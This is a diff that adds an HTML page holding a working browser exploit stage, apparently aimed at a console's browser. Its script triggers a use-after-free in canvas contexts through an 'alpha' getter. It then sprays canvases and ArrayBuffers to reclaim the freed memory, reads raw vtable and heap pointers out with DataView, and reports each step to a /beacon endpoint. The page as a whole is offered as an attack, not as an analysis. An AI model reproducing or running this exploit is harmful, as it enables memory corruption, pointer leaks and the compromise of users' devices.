@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4V two-stage: same-type reclaim then AB reclaim raw dump</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4V: two-stage raw context dump — same-type reclaim, free, AB reclaim, DataView 768B (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4V: f4u proved same-type reclaim gives clean state doubles, no pointers.
+  The raw pointers (vtable+0=eboot, m_canvas+32=heap, m_buffer+112=heap state,
+  lineDash buffer) live in the context object / unexposed state offsets.
+
+  Two-stage shot:
+    1. trigger UAF (bmr+alpha, 1x1), innerCtx freed.
+    2. same-type spray 300 canvases -> spray[11] reclaims slot (live ctx with
+       REAL data: vtable, m_canvas, m_buffer, state).
+    3. spray[11].setLineDash + save x20 (state to heap H, lineDash buffer heap).
+    4. confirm alias via innerCtx.lineWidth.
+    5. FREE spray[11]: drop refs + GC pressure. Slot now freed (spray[11]'s
+       data may persist or be Sony-zeroed).
+    6. AB(768) spray 500. One lands on the freed spray[11] slot.
+    7. DataView scan all 500 ABs for nonzero -> the one with spray[11]'s data.
+    8. dump its raw 768 bytes (f2h per 8B): vtable+0, m_canvas+32,
+       m_buffer+112, state+128. POINTER LEAK.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+var _imgs = []; for (var i = 0; i < 40; i++) _imgs.push(new Image());
+var _ix = 0;
+function bk(tag, d) {
+  var img = _imgs[_ix++] || (new Image());
+  img.src = '/beacon/F4V-' + tag + '?d=' + encodeURIComponent(String(d).slice(0, 800)) + '&t=' + Date.now();
+}
+var _f64 = new ArrayBuffer(8); var _bu = new Uint32Array(_f64); var _fd = new Float64Array(_f64);
+function f2h(v) { _fd[0] = v; return (_bu[1] >>> 0).toString(16).padStart(8,'0') + (_bu[0] >>> 0).toString(16).padStart(8,'0'); }
+function u64hex(dv, off) { return '0x' + ('00000000'+dv.getUint32(off+4,true).toString(16)).slice(-8) + ('00000000'+dv.getUint32(off,true).toString(16)).slice(-8); }
+bk('BOOT', navigator.userAgent.slice(0, 80));
+
+/* 1. trigger UAF */
+var canvas = document.createElement('canvas');
+canvas.width = 1; canvas.height = 1;
+var innerCtx = null;
+var uafOpts = {};
+Object.defineProperty(uafOpts, 'alpha', { get: function() { innerCtx = canvas.getContext('2d'); return true; }});
+var bmrCtx = canvas.getContext('bitmaprenderer', uafOpts);
+bk('UAF', 'inner=' + (innerCtx ? 'OK' : 'NULL') + ' bmr=' + (bmrCtx ? 'OK' : 'NULL'));
+if (!innerCtx) { bk('FAIL', 'no inner'); throw new Error('no inner'); }
+
+for (var f = 0; f < 600; f++) { var tmp = new ArrayBuffer(16); }
+
+/* 2. same-type spray 300 */
+var spray = [], sprayCtx = [];
+for (var s = 0; s < 300; s++) {
+  var c = document.createElement('canvas'); c.width = 1; c.height = 1;
+  var x = c.getContext('2d'); x.lineWidth = 1 + s * 0.001;
+  spray.push(c); sprayCtx.push(x);
+}
+bk('SPRAY-ST', 'n=300');
+
+/* 3. identify + prep spray[11] */
+var lw0 = innerCtx.lineWidth;
+var sIdx = Math.round((lw0 - 1) * 1000);
+var R = sprayCtx[sIdx] || sprayCtx[0];
+bk('ALIAS', 'lw=' + lw0 + ' -> spray[' + sIdx + ']');
+try { R.setLineDash([1.1,2.2,3.3,4.4,5.5,6.6]); } catch(e) {}
+try { for (var k = 0; k < 20; k++) R.save(); } catch(e) {}
+bk('PREP', 'setLineDash + save20 on spray[' + sIdx + ']');
+
+/* 4. confirm alias */
+bk('ALIAS2', 'innerCtx.lineWidth=' + innerCtx.lineWidth + ' hex=' + f2h(innerCtx.lineWidth));
+
+/* 5. FREE spray[11] + GC pressure */
+var freed = spray[sIdx];
+var freedCtx = sprayCtx[sIdx];
+spray[sIdx] = null; sprayCtx[sIdx] = null;
+bk('FREE', 'dropped spray[' + sIdx + '], GC pressure');
+var gc = [];
+for (var g = 0; g < 400; g++) { try { gc.push(new ArrayBuffer(1048576)); } catch(e) { break; } }
+gc = null;
+bk('GC', 'pressure done');
+
+/* 6. AB(768) spray 500 */
+var abs = [], dvs = [];
+for (var a = 0; a < 500; a++) { var ab = new ArrayBuffer(768); abs.push(ab); dvs.push(new DataView(ab)); }
+bk('SPRAY-AB', 'n=500');
+
+/* 7. scan for nonzero ABs (the one with spray[11]'s freed data) */
+var nonzero = [];
+for (var a = 0; a < 500; a++) {
+  var dv = dvs[a];
+  var nz = 0;
+  for (var off = 0; off < 768; off += 8) { if (dv.getUint32(off, true) !== 0 || dv.getUint32(off+4, true) !== 0) nz++; }
+  if (nz > 0) nonzero.push({ idx: a, nz: nz });
+}
+bk('NONZERO', nonzero.length + ' ABs with nonzero data; idx: ' + nonzero.slice(0,10).map(function(x){return x.idx+'('+x.nz+')';}).join(','));
+
+/* 8. raw dump of each nonzero AB (768 bytes as 8B doubles) */
+for (var n = 0; n < Math.min(nonzero.length, 3); n++) {
+  var a = nonzero[n].idx;
+  var dv = dvs[a];
+  var dump = [];
+  for (var off = 0; off < 768; off += 8) {
+    var lo = dv.getUint32(off, true), hi = dv.getUint32(off+4, true);
+    if (lo !== 0 || hi !== 0) {
+      dump.push('+' + off + ':' + ('00000000'+hi.toString(16)).slice(-8) + ('00000000'+lo.toString(16)).slice(-8));
+    }
+  }
+  bk('DUMP' + n + '-AB' + a, dump.length + ' nonzero qwords: ' + dump.slice(0, 40).join(' '));
+}
+bk('DONE', 'two-stage raw dump complete');
+</script>
+</body>
+</html>
